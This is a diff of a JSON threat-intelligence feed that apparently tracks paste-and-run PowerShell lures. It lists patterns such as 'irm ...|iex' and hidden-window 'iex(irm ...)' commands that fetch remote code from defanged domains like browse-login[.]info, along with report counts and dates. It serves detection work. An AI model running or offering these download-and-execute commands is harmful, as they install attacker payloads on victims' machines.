@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 81,
-    "ReportCount": 81,
-    "FirstSeen": "2026-11-25T23:20:50.781000+00:00",
+    "DistinctPayloadCount": 80,
+    "ReportCount": 80,
+    "FirstSeen": "2026-11-26T03:39:17.631000+00:00",
     "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
-      "cmwwqyouc07dh0omlolqmo2dw",
       "cmwx071yw0c8v0omlp9z99b26",
       "cmwx5xlvf0dhd0omlllskz3uu",
       "cmwx9xrcu0dyy0omlur2m2nt0",
@@ -99,7 +98,6 @@
       "irm 'browse-login[.]info/2b4f13a0ca6dcdfe'|iex;",
       "irm 'browse-login[.]info/66a3105c05a5b069'|iex;",
       "irm 'browse-login[.]info/83ce1560fce0ed88'|iex;",
-      "irm 'browse-login[.]info/96598984d8229501'|iex;",
       "irm 'browse-login[.]info/b8ccba9641d429ee'|iex;",
       "irm 'browse-login[.]info/eaa84dd940b7e8af'|iex;",
       "irm 'codes-veri.beer/00e6b98ae51df384'|iex;",
@@ -771,11 +769,10 @@
   {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 6,
-    "FirstSeen": "2026-11-25T23:34:00.107000+00:00",
+    "ReportCount": 5,
+    "FirstSeen": "2026-11-26T14:59:30.123000+00:00",
     "LastSeen": "2026-12-01T07:01:55.040000+00:00",
     "ReportIds": [
-      "cmwwrflwh07q50omlekf5zm7a",
       "cmwxoht2w0fc80oml53cyksew",
       "cmwxzxe6v0fw30omliqif8ni7",
       "cmx23xm3o037u0oml286cojos",
